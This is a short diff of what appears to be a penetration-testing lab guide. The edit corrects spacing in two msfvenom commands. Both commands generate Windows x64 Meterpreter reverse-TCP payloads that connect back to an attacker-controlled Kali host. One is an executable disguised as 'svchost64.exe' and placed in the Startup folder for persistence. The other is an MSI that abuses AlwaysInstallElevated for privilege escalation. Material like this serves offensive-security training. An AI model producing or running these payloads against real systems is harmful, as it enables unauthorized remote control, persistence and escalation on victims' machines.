@@ -56,8 +56,8 @@ Windows IP: 10.0.17.56<br>
 
 ### Creating a regular 64 bit exe for Startup folder as well as a MSI for AlwaysInstallElevated.
 ```
-msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=PORT-f exe > svchost64.exe
-msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=PORT-f msi > elevate.msi
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=PORT -f exe > svchost64.exe
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=PORT -f msi > elevate.msi
 ```
 PORT=your port of choice, probably 4444<br>
 
